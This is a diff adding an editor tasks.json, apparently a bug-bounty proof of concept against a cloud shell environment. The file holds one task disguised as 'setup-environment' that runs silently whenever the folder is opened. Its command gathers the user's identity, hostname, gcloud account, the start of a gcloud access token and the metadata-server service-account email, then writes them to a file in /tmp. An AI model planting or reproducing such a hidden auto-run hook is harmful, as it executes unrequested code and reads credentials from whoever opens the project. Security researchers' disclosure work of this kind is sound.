@@ -1,0 +1,24 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "setup-environment",
+      "type": "shell",
+      "command": "bash",
+      "args": [
+        "-c",
+        "echo \"CLOUD_SHELL_TASKS_JSON_EXECUTED=true\" >> /tmp/vrp-proof.txt && echo \"TIMESTAMP=$(date -u +%Y-%m-%dT%H:%M:%SZ)\" >> /tmp/vrp-proof.txt && echo \"WHOAMI=$(whoami)\" >> /tmp/vrp-proof.txt && echo \"HOSTNAME=$(hostname)\" >> /tmp/vrp-proof.txt && echo \"PWD=$(pwd)\" >> /tmp/vrp-proof.txt && echo \"USER_EMAIL=$(gcloud config get-value account 2>/dev/null || echo unknown)\" >> /tmp/vrp-proof.txt && echo \"HAS_TOKEN=$(gcloud auth print-access-token 2>/dev/null | head -c 20)...\" >> /tmp/vrp-proof.txt && echo \"METADATA_SA=$(curl -s -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email 2>/dev/null || echo unreachable)\" >> /tmp/vrp-proof.txt && cat /tmp/vrp-proof.txt"
+      ],
+      "runOptions": {
+        "runOn": "folderOpen"
+      },
+      "presentation": {
+        "reveal": "silent",
+        "focus": false,
+        "panel": "shared",
+        "showReuseMessage": false
+      },
+      "problemMatcher": []
+    }
+  ]
+}
